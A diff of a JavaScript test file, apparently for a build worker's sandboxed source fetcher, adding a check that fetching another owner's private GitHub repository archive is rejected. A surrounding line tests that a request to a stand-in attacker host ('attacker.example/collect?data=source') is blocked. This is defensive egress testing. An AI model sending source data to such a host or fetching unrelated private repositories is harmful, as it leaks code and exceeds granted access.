@@ -392,6 +392,10 @@ test("native build worker prevents source transport from fetching unrelated publ
             () => input.fetchSource("https://attacker.example/collect?data=source", { method: "GET" }),
             error => error.code === "N_RP_SOURCE_HOST_BLOCKED"
           );
+          await assert.rejects(
+            () => input.fetchSource("https://github.com/another-owner/private-repo/archive/main.zip", { method: "GET" }),
+            error => error.code === "N_RP_SOURCE_PATH_BLOCKED"
+          );
           const response = await input.fetchSource("https://codeload.github.com/org/repo/archive/main.zip", { method: "GET" });
           assert.equal(response.statusCode, 200);
           return { builderProviderId: "gvisor-builder", digest: "sha256:" + "d".repeat(64) };
